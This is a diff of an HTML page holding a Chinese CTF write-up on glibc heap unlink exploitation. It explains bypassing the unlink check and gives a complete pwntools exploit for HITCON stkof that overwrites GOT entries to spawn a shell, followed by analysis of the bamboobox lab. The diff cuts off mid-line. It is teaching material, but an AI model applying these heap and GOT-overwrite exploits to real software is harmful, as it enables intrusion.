-<h3 id="绕过技巧"><a href="#绕过技巧" class="headerlink" title="绕过技巧"></a>绕过技巧</h3><figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs c">define <span class="hljs-title function_">unlink</span><span class="hljs-params">(P, BK, FD)</span> &#123;                                            \<br>    FD = P-&gt;fd;                                   \FD = <span class="hljs-number">0x602268</span><br>    BK = P-&gt;bk;                                   \BK = <span class="hljs-number">0x602270</span><br>    <span class="hljs-keyword">if</span> (__builtin_expect (FD-&gt;bk != P || BK-&gt;fd != P, <span class="hljs-number">0</span>))    \FD-&gt;bk  = *(<span class="hljs-number">0x602268</span>+<span class="hljs-number">0x18</span>) | *(<span class="hljs-number">0x602280</span>) = P <br>	\ BK-&gt;fd = *(<span class="hljs-number">0x602270</span>+<span class="hljs-number">0x10</span>) = *(<span class="hljs-number">0x602280</span>) = P ,绕过！              <br>             malloc_printerr (check_action, <span class="hljs-string">&quot;corrupted double-linked list&quot;</span>, P, AV);<br>    FD-&gt;bk = BK;                                  \*(<span class="hljs-number">0x602268</span>+<span class="hljs-number">0x18</span>) | *(<span class="hljs-number">0x602280</span>)  = <span class="hljs-number">0x602270</span><br>    BK-&gt;fd = FD;                                  \ *(<span class="hljs-number">0x602270</span>+<span class="hljs-number">0x10</span>) | *(<span class="hljs-number">0x602280</span>) = <span class="hljs-number">0x602268</span><br>    ...<br>&#125;<br></code></pre></td></tr></table></figure>
+<h3 id="绕过技巧"><a href="#绕过技巧" class="headerlink" title="绕过技巧"></a>绕过技巧</h3><figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">define <span class="title function_">unlink</span><span class="params">(P, BK, FD)</span> &#123;                                            \</span><br><span class="line">    FD = P-&gt;fd;                                   \FD = <span class="number">0x602268</span></span><br><span class="line">    BK = P-&gt;bk;                                   \BK = <span class="number">0x602270</span></span><br><span class="line">    <span class="keyword">if</span> (__builtin_expect (FD-&gt;bk != P || BK-&gt;fd != P, <span class="number">0</span>))    \FD-&gt;bk  = *(<span class="number">0x602268</span>+<span class="number">0x18</span>) | *(<span class="number">0x602280</span>) = P </span><br><span class="line">	\ BK-&gt;fd = *(<span class="number">0x602270</span>+<span class="number">0x10</span>) = *(<span class="number">0x602280</span>) = P ,绕过！              </span><br><span class="line">             malloc_printerr (check_action, <span class="string">&quot;corrupted double-linked list&quot;</span>, P, AV);</span><br><span class="line">    FD-&gt;bk = BK;                                  \*(<span class="number">0x602268</span>+<span class="number">0x18</span>) | *(<span class="number">0x602280</span>)  = <span class="number">0x602270</span></span><br><span class="line">    BK-&gt;fd = FD;                                  \ *(<span class="number">0x602270</span>+<span class="number">0x10</span>) | *(<span class="number">0x602280</span>) = <span class="number">0x602268</span></span><br><span class="line">    ...</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
 <ol>
 <li>绕过检查可以总结成：$FD-&gt;bk &#x3D;&#x3D; P$ 和 $BK-&gt;fd &#x3D;&#x3D; P$，等价于： $<em>(P_fd + 0x18) &#x3D;&#x3D; P$ 和 $</em>(P_bk + 0x10) &#x3D;&#x3D; P$</li>
 <li>可以构造成</li>
 </ol>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs text">P_fd = P - 0x18<br>P_bk = P - 0x10<br></code></pre></td></tr></table></figure>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">P_fd = P - 0x18</span><br><span class="line">P_bk = P - 0x10</span><br></pre></td></tr></table></figure>
 
 <p>即：</p>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs text">FD = P - 0x18<br>FD-&gt;bk = (P - 0x18) + 0x18 = P → 内容等于 P（绕过）<br><br>BK = P - 0x10<br>BK-&gt;fd = (P - 0x10) + 0x10 = P → 内容等于 P（绕过）<br></code></pre></td></tr></table></figure>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">FD = P - 0x18</span><br><span class="line">FD-&gt;bk = (P - 0x18) + 0x18 = P → 内容等于 P（绕过）</span><br><span class="line"></span><br><span class="line">BK = P - 0x10</span><br><span class="line">BK-&gt;fd = (P - 0x10) + 0x10 = P → 内容等于 P（绕过）</span><br></pre></td></tr></table></figure>
 
 <p>总结起来就是：<strong>让 <code>P-&gt;fd</code> 指向 <code>P - 0x18</code>，<code>P-&gt;bk</code> 指向 <code>P - 0x10</code>，就能绕过 <code>FD-&gt;bk == P</code> 和 <code>BK-&gt;fd == P</code> 检查，并使 <code>\*P</code> 被覆写为 <code>P - 0x18</code>。</strong></p>
 <h2 id="2014-HITCON-stkof"><a href="#2014-HITCON-stkof" class="headerlink" title="2014 HITCON stkof"></a>2014 HITCON stkof</h2><ol>
@@ -594,31 +223,31 @@
 <li>先 leak 后 getshell</li>
 </ol>
 <p><strong>EXP：</strong></p>
-<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span> *<br><br><span class="hljs-keyword">from</span> LibcSearcher <span class="hljs-keyword">import</span> *<br>context.log_level = <span class="hljs-string">&#x27;debug&#x27;</span><br><br><span class="hljs-comment">#libc = ELF(&#x27;./libc.so.6&#x27;)</span><br><span class="hljs-comment">#sh = process(&quot;./stkof&quot;)</span><br>sh = remote(<span class="hljs-string">&quot;node5.buuoj.cn&quot;</span>,<span class="hljs-number">25830</span>)<br>stkof = ELF(<span class="hljs-string">&#x27;./stkof&#x27;</span>)<br>head = <span class="hljs-number">0x602140</span><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">malloc</span>(<span class="hljs-params">size</span>):<br>    sh.sendline(<span class="hljs-string">b&#x27;1&#x27;</span>)<br>    sh.sendline(<span class="hljs-built_in">str</span>(size))<br>    sh.recvuntil(<span class="hljs-string">b&#x27;OK\n&#x27;</span>)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">edit</span>(<span class="hljs-params">idx,size,content</span>):<br>    sh.sendline(<span class="hljs-string">b&#x27;2&#x27;</span>)<br>    sh.sendline(<span class="hljs-built_in">str</span>(idx))<br>    sh.sendline(<span class="hljs-built_in">str</span>(size))<br>    sh.send(content)<br>    sh.recvuntil(<span class="hljs-string">&#x27;OK\n&#x27;</span>)<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">free</span>(<span class="hljs-params">idx</span>):<br>    sh.sendline(<span class="hljs-string">b&#x27;3&#x27;</span>)<br>    sh.sendline(<span class="hljs-built_in">str</span>(idx))<br><br><br>malloc(<span class="hljs-number">0x100</span>)   <br>malloc(<span class="hljs-number">0x30</span>)    <br>malloc(<span class="hljs-number">0x80</span>)   <br><br>payload = p64(<span class="hljs-number">0</span>)        <span class="hljs-comment">#pre_size = 0</span><br>payload += p64(<span class="hljs-number">0x20</span>)    <span class="hljs-comment">#fake size</span><br>payload += p64(head + <span class="hljs-number">0x10</span> - <span class="hljs-number">0x18</span>) <br>payload += p64(head + <span class="hljs-number">0x10</span> - <span class="hljs-number">0x10</span>) <br>payload += p64(<span class="hljs-number">0x20</span>)    <br><br>payload = payload.ljust(<span class="hljs-number">0x30</span>,<span class="hljs-string">b&#x27;a&#x27;</span>)<br>payload += p64(<span class="hljs-number">0x30</span>)   <br><br>payload += p64(<span class="hljs-number">0x90</span>)    <br><br>edit(<span class="hljs-number">2</span>, <span class="hljs-built_in">len</span>(payload), payload) <br><br>free(<span class="hljs-number">3</span>) <br>sh.recvuntil(<span class="hljs-string">&#x27;OK\n&#x27;</span>)<br><br>payload2 = <span class="hljs-string">b&#x27;a&#x27;</span> * <span class="hljs-number">8</span> + p64(stkof.got[<span class="hljs-string">&#x27;free&#x27;</span>]) + p64(stkof.got[<span class="hljs-string">&#x27;puts&#x27;</span>]) + p64(stkof.got[<span class="hljs-string">&#x27;atoi&#x27;</span>])<br><br>edit(<span class="hljs-number">2</span>,<span class="hljs-built_in">len</span>(payload2),payload2)   <br>payload3 = p64(stkof.plt[<span class="hljs-string">&#x27;puts&#x27;</span>])<br><br>edit(<span class="hljs-number">0</span>,<span class="hljs-built_in">len</span>(payload3),payload3)    <br><br>free(<span class="hljs-number">1</span>)                     <br><br>puts_addr = u64(sh.recvuntil(<span class="hljs-string">&#x27;\nOK\n&#x27;</span>, drop=<span class="hljs-literal">True</span>).ljust(<span class="hljs-number">8</span>,<span class="hljs-string">b&#x27;\x00&#x27;</span>))    <br><span class="hljs-comment">#</span><br><span class="hljs-comment"># libc_base = puts_addr - libc.symbols[&#x27;puts&#x27;]</span><br><span class="hljs-comment"># binsh_addr = libc_base + next(libc.search(b&#x27;/bin/sh&#x27;))</span><br><span class="hljs-comment"># system_addr = libc_base + libc.symbols[&#x27;system&#x27;]</span><br><span class="hljs-comment">#</span><br>libc = LibcSearcher(<span class="hljs-string">&#x27;puts&#x27;</span>,puts_addr)<br>libc_base = puts_addr - libc.dump(<span class="hljs-string">&#x27;puts&#x27;</span>)<br>system_addr = libc_base + libc.dump(<span class="hljs-string">&#x27;system&#x27;</span>)<br><br>payload4 = p64(system_addr)<br>binsh_addr =libc_base + libc.dump(<span class="hljs-string">&#x27;str_bin_sh&#x27;</span>)<br><br>edit(<span class="hljs-number">2</span>, <span class="hljs-built_in">len</span>(payload4), payload4)<br>sh.send(p64(binsh_addr))<br>sh.interactive()<br></code></pre></td></tr></table></figure>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line"><span class="keyword">from</span> LibcSearcher <span class="keyword">import</span> *</span><br><span class="line">context.log_level = <span class="string">&#x27;debug&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment">#libc = ELF(&#x27;./libc.so.6&#x27;)</span></span><br><span class="line"><span class="comment">#sh = process(&quot;./stkof&quot;)</span></span><br><span class="line">sh = remote(<span class="string">&quot;node5.buuoj.cn&quot;</span>,<span class="number">25830</span>)</span><br><span class="line">stkof = ELF(<span class="string">&#x27;./stkof&#x27;</span>)</span><br><span class="line">head = <span class="number">0x602140</span></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">malloc</span>(<span class="params">size</span>):</span><br><span class="line">    sh.sendline(<span class="string">b&#x27;1&#x27;</span>)</span><br><span class="line">    sh.sendline(<span class="built_in">str</span>(size))</span><br><span class="line">    sh.recvuntil(<span class="string">b&#x27;OK\n&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">edit</span>(<span class="params">idx,size,content</span>):</span><br><span class="line">    sh.sendline(<span class="string">b&#x27;2&#x27;</span>)</span><br><span class="line">    sh.sendline(<span class="built_in">str</span>(idx))</span><br><span class="line">    sh.sendline(<span class="built_in">str</span>(size))</span><br><span class="line">    sh.send(content)</span><br><span class="line">    sh.recvuntil(<span class="string">&#x27;OK\n&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">free</span>(<span class="params">idx</span>):</span><br><span class="line">    sh.sendline(<span class="string">b&#x27;3&#x27;</span>)</span><br><span class="line">    sh.sendline(<span class="built_in">str</span>(idx))</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">malloc(<span class="number">0x100</span>)   </span><br><span class="line">malloc(<span class="number">0x30</span>)    </span><br><span class="line">malloc(<span class="number">0x80</span>)   </span><br><span class="line"></span><br><span class="line">payload = p64(<span class="number">0</span>)        <span class="comment">#pre_size = 0</span></span><br><span class="line">payload += p64(<span class="number">0x20</span>)    <span class="comment">#fake size</span></span><br><span class="line">payload += p64(head + <span class="number">0x10</span> - <span class="number">0x18</span>) </span><br><span class="line">payload += p64(head + <span class="number">0x10</span> - <span class="number">0x10</span>) </span><br><span class="line">payload += p64(<span class="number">0x20</span>)    </span><br><span class="line"></span><br><span class="line">payload = payload.ljust(<span class="number">0x30</span>,<span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">payload += p64(<span class="number">0x30</span>)   </span><br><span class="line"></span><br><span class="line">payload += p64(<span class="number">0x90</span>)    </span><br><span class="line"></span><br><span class="line">edit(<span class="number">2</span>, <span class="built_in">len</span>(payload), payload) </span><br><span class="line"></span><br><span class="line">free(<span class="number">3</span>) </span><br><span class="line">sh.recvuntil(<span class="string">&#x27;OK\n&#x27;</span>)</span><br><span class="line"></span><br><span class="line">payload2 = <span class="string">b&#x27;a&#x27;</span> * <span class="number">8</span> + p64(stkof.got[<span class="string">&#x27;free&#x27;</span>]) + p64(stkof.got[<span class="string">&#x27;puts&#x27;</span>]) + p64(stkof.got[<span class="string">&#x27;atoi&#x27;</span>])</span><br><span class="line"></span><br><span class="line">edit(<span class="number">2</span>,<span class="built_in">len</span>(payload2),payload2)   </span><br><span class="line">payload3 = p64(stkof.plt[<span class="string">&#x27;puts&#x27;</span>])</span><br><span class="line"></span><br><span class="line">edit(<span class="number">0</span>,<span class="built_in">len</span>(payload3),payload3)    </span><br><span class="line"></span><br><span class="line">free(<span class="number">1</span>)                     </span><br><span class="line"></span><br><span class="line">puts_addr = u64(sh.recvuntil(<span class="string">&#x27;\nOK\n&#x27;</span>, drop=<span class="literal">True</span>).ljust(<span class="number">8</span>,<span class="string">b&#x27;\x00&#x27;</span>))    </span><br><span class="line"><span class="comment">#</span></span><br><span class="line"><span class="comment"># libc_base = puts_addr - libc.symbols[&#x27;puts&#x27;]</span></span><br><span class="line"><span class="comment"># binsh_addr = libc_base + next(libc.search(b&#x27;/bin/sh&#x27;))</span></span><br><span class="line"><span class="comment"># system_addr = libc_base + libc.symbols[&#x27;system&#x27;]</span></span><br><span class="line"><span class="comment">#</span></span><br><span class="line">libc = LibcSearcher(<span class="string">&#x27;puts&#x27;</span>,puts_addr)</span><br><span class="line">libc_base = puts_addr - libc.dump(<span class="string">&#x27;puts&#x27;</span>)</span><br><span class="line">system_addr = libc_base + libc.dump(<span class="string">&#x27;system&#x27;</span>)</span><br><span class="line"></span><br><span class="line">payload4 = p64(system_addr)</span><br><span class="line">binsh_addr =libc_base + libc.dump(<span class="string">&#x27;str_bin_sh&#x27;</span>)</span><br><span class="line"></span><br><span class="line">edit(<span class="number">2</span>, <span class="built_in">len</span>(payload4), payload4)</span><br><span class="line">sh.send(p64(binsh_addr))</span><br><span class="line">sh.interactive()</span><br></pre></td></tr></table></figure>
 
-<h2 id="HITCON-Training-Lab-Unlink"><a href="#HITCON-Training-Lab-Unlink" class="headerlink" title="HITCON Training Lab - Unlink"></a>HITCON Training Lab - Unlink</h2><h3 id="Checksec"><a href="#Checksec" class="headerlink" title="Checksec"></a>Checksec</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-comment"># zer0ptr @ DESKTOP-FHEMUHT in ~/CTF-Pwn/heap/unlink/hitcontraining_unlink [15:14:56]</span><br>$ checksec bamboobox<br>[*] <span class="hljs-string">&#x27;/home/zer0ptr/CTF-Pwn/heap/unlink/hitcontraining_unlink/bamboobox&#x27;</span><br>    Arch:       amd64-64-little<br>    RELRO:      Partial RELRO<br>    Stack:      Canary found<br>    NX:         NX enabled<br>    PIE:        No PIE (0x400000)<br>    Stripped:   No<br></code></pre></td></tr></table></figure>
+<h2 id="HITCON-Training-Lab-Unlink"><a href="#HITCON-Training-Lab-Unlink" class="headerlink" title="HITCON Training Lab - Unlink"></a>HITCON Training Lab - Unlink</h2><h3 id="Checksec"><a href="#Checksec" class="headerlink" title="Checksec"></a>Checksec</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># zer0ptr @ DESKTOP-FHEMUHT in ~/CTF-Pwn/heap/unlink/hitcontraining_unlink [15:14:56]</span></span><br><span class="line">$ checksec bamboobox</span><br><span class="line">[*] <span class="string">&#x27;/home/zer0ptr/CTF-Pwn/heap/unlink/hitcontraining_unlink/bamboobox&#x27;</span></span><br><span class="line">    Arch:       amd64-64-little</span><br><span class="line">    RELRO:      Partial RELRO</span><br><span class="line">    Stack:      Canary found</span><br><span class="line">    NX:         NX enabled</span><br><span class="line">    PIE:        No PIE (0x400000)</span><br><span class="line">    Stripped:   No</span><br></pre></td></tr></table></figure>
 
 <p><strong>NO PIE</strong></p>
-<h3 id="分析"><a href="#分析" class="headerlink" title="分析"></a>分析</h3><h4 id="main函数"><a href="#main函数" class="headerlink" title="main函数"></a>main函数</h4><figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br></pre></td><td class="code"><pre><code class="hljs c"><span class="hljs-type">int</span> __fastcall <span class="hljs-title function_">main</span><span class="hljs-params">(<span class="hljs-type">int</span> argc, <span class="hljs-type">const</span> <span class="hljs-type">char</span> **argv, <span class="hljs-type">const</span> <span class="hljs-type">char</span> **envp)</span><br>&#123;<br>  <span class="hljs-type">void</span> (**v4)(<span class="hljs-type">void</span>); <span class="hljs-comment">// [rsp+8h] [rbp-18h]</span><br>  <span class="hljs-type">char</span> buf[<span class="hljs-number">8</span>]; <span class="hljs-comment">// [rsp+10h] [rbp-10h] BYREF</span><br>  <span class="hljs-type">unsigned</span> __int64 v6; <span class="hljs-comment">// [rsp+18h] [rbp-8h]</span><br><br>  v6 = __readfsqword(<span class="hljs-number">0x28u</span>);<br>  setvbuf(<span class="hljs-built_in">stdout</span>, <span class="hljs-number">0</span>, <span class="hljs-number">2</span>, <span class="hljs-number">0</span>);<br>  setvbuf(<span class="hljs-built_in">stdin</span>, <span class="hljs-number">0</span>, <span class="hljs-number">2</span>, <span class="hljs-number">0</span>);<br>  v4 = (<span class="hljs-type">void</span> (**)(<span class="hljs-type">void</span>))<span class="hljs-built_in">malloc</span>(<span class="hljs-number">0x10u</span>);<br>  *v4 = (<span class="hljs-type">void</span> (*)(<span class="hljs-type">void</span>))hello_message;<br>  v4[<span class="hljs-number">1</span>] = (<span class="hljs-type">void</span> (*)(<span class="hljs-type">void</span>))goodbye_message;<br>  (*v4)();<br>  <span class="hljs-keyword">while</span> ( <span class="hljs-number">1</span> )<br>  &#123;<br>    menu();<br>    read(<span class="hljs-number">0</span>, buf, <span class="hljs-number">8u</span>);<br>    <span class="hljs-keyword">switch</span> ( atoi(buf) )<br>    &#123;<br>      <span class="hljs-keyword">case</span> <span class="hljs-number">1</span>:<br>        show_item();<br>        <span class="hljs-keyword">break</span>;<br>      <span class="hljs-keyword">case</span> <span class="hljs-number">2</span>:<br>        add_item();<br>        <span class="hljs-keyword">break</span>;<br>      <span class="hljs-keyword">case</span> <span class="hljs-number">3</span>:<br>        change_item();<br>        <span class="hljs-keyword">break</span>;<br>      <span class="hljs-keyword">case</span> <span class="hljs-number">4</span>:<br>        remove_item();<br>        <span class="hljs-keyword">break</span>;<br>      <span class="hljs-keyword">case</span> <span class="hljs-number">5</span>:<br>        v4[<span class="hljs-number">1</span>]();<br>        <span class="hljs-built_in">exit</span>(<span class="hljs-number">0</span>);<br>      <span class="hljs-keyword">default</span>:<br>        <span class="hljs-built_in">puts</span>(<span class="hljs-string">&quot;invaild choice!!!&quot;</span>);<br>        <span class="hljs-keyword">break</span>;<br>    &#125;<br>  &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+<h3 id="分析"><a href="#分析" class="headerlink" title="分析"></a>分析</h3><h4 id="main函数"><a href="#main函数" class="headerlink" title="main函数"></a>main函数</h4><figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">int</span> __fastcall <span class="title function_">main</span><span class="params">(<span class="type">int</span> argc, <span class="type">const</span> <span class="type">char</span> **argv, <span class="type">const</span> <span class="type">char</span> **envp)</span></span><br><span class="line">&#123;</span><br><span class="line">  <span class="type">void</span> (**v4)(<span class="type">void</span>); <span class="comment">// [rsp+8h] [rbp-18h]</span></span><br><span class="line">  <span class="type">char</span> buf[<span class="number">8</span>]; <span class="comment">// [rsp+10h] [rbp-10h] BYREF</span></span><br><span class="line">  <span class="type">unsigned</span> __int64 v6; <span class="comment">// [rsp+18h] [rbp-8h]</span></span><br><span class="line"></span><br><span class="line">  v6 = __readfsqword(<span class="number">0x28u</span>);</span><br><span class="line">  setvbuf(<span class="built_in">stdout</span>, <span class="number">0</span>, <span class="number">2</span>, <span class="number">0</span>);</span><br><span class="line">  setvbuf(<span class="built_in">stdin</span>, <span class="number">0</span>, <span class="number">2</span>, <span class="number">0</span>);</span><br><span class="line">  v4 = (<span class="type">void</span> (**)(<span class="type">void</span>))<span class="built_in">malloc</span>(<span class="number">0x10u</span>);</span><br><span class="line">  *v4 = (<span class="type">void</span> (*)(<span class="type">void</span>))hello_message;</span><br><span class="line">  v4[<span class="number">1</span>] = (<span class="type">void</span> (*)(<span class="type">void</span>))goodbye_message;</span><br><span class="line">  (*v4)();</span><br><span class="line">  <span class="keyword">while</span> ( <span class="number">1</span> )</span><br><span class="line">  &#123;</span><br><span class="line">    menu();</span><br><span class="line">    read(<span class="number">0</span>, buf, <span class="number">8u</span>);</span><br><span class="line">    <span class="keyword">switch</span> ( atoi(buf) )</span><br><span class="line">    &#123;</span><br><span class="line">      <span class="keyword">case</span> <span class="number">1</span>:</span><br><span class="line">        show_item();</span><br><span class="line">        <span class="keyword">break</span>;</span><br><span class="line">      <span class="keyword">case</span> <span class="number">2</span>:</span><br><span class="line">        add_item();</span><br><span class="line">        <span class="keyword">break</span>;</span><br><span class="line">      <span class="keyword">case</span> <span class="number">3</span>:</span><br><span class="line">        change_item();</span><br><span class="line">        <span class="keyword">break</span>;</span><br><span class="line">      <span class="keyword">case</span> <span class="number">4</span>:</span><br><span class="line">        remove_item();</span><br><span class="line">        <span class="keyword">break</span>;</span><br><span class="line">      <span class="keyword">case</span> <span class="number">5</span>:</span><br><span class="line">        v4[<span class="number">1</span>]();</span><br><span class="line">        <span class="built_in">exit</span>(<span class="number">0</span>);</span><br><span class="line">      <span class="keyword">default</span>:</span><br><span class="line">        <span class="built_in">puts</span>(<span class="string">&quot;invaild choice!!!&quot;</span>);</span><br><span class="line">        <span class="keyword">break</span>;</span><br><span class="line">    &#125;</span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
 <p>然后ida反编译查看main函数，各功能一目了然。注意到每次输入choice后，都要通过atoi()函数来将其转为整型，这是漏洞利用的关键之一；</p>
 <p>show_item:</p>
-<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><code class="hljs c"><span class="hljs-type">int</span> <span class="hljs-title function_">show_item</span><span class="hljs-params">()</span><br>&#123;<br>  <span class="hljs-type">int</span> i; <span class="hljs-comment">// [rsp+Ch] [rbp-4h]</span><br><br>  <span class="hljs-keyword">if</span> ( !num )<br>    <span class="hljs-keyword">return</span> <span class="hljs-built_in">puts</span>(<span class="hljs-string">&quot;No item in the box&quot;</span>);<br>  <span class="hljs-keyword">for</span> ( i = <span class="hljs-number">0</span>; i &lt;= <span class="hljs-number">99</span>; ++i )<br>  &#123;<br>    <span class="hljs-keyword">if</span> ( *((_QWORD *)&amp;unk_6020C8 + <span class="hljs-number">2</span> * i) )<br>      <span class="hljs-built_in">printf</span>(<span class="hljs-string">&quot;%d : %s&quot;</span>, i, *((<span class="hljs-type">const</span> <span class="hljs-type">char</span> **)&amp;unk_6020C8 + <span class="hljs-number">2</span> * i));<br>  &#125;<br>  <span class="hljs-keyword">return</span> <span 